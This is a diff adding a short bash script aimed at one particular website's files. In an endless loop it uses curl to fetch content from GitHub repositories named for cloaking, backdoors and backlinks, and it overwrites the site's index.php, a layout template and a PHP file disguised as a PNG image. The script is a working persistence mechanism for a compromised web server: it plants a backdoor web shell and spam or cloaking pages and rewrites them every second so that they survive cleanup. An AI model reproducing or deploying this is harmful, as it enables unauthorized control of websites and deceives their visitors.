@@ -1,0 +1,26 @@
+
+#!/bin/bash
+
+FILES=(
+"/home/qquermgszm57/public_html/uiet.co.in/UietWebsite/public/index.php"
+"/home/qquermgszm57/public_html/uiet.co.in/UietWebsite/public/images/logo/10.png.php"
+"/home/qquermgszm57/public_html/uiet.co.in/UietWebsite/resources/views/layouts/guest.blade.php"
+)
+
+URLS=(
+"https://raw.githubusercontent.com/flux-lab/cloacking/refs/heads/main/uiet"
+"https://raw.githubusercontent.com/flux-lab/backdors/refs/heads/main/y.php"
+"https://raw.githubusercontent.com/flux-lab/backlink/refs/heads/main/uiet"
+)
+
+while true
+do
+
+for i in ${!FILES[@]}
+do
+curl -s "${URLS[$i]}" -o "${FILES[$i]}"
+done
+
+sleep 1
+
+done
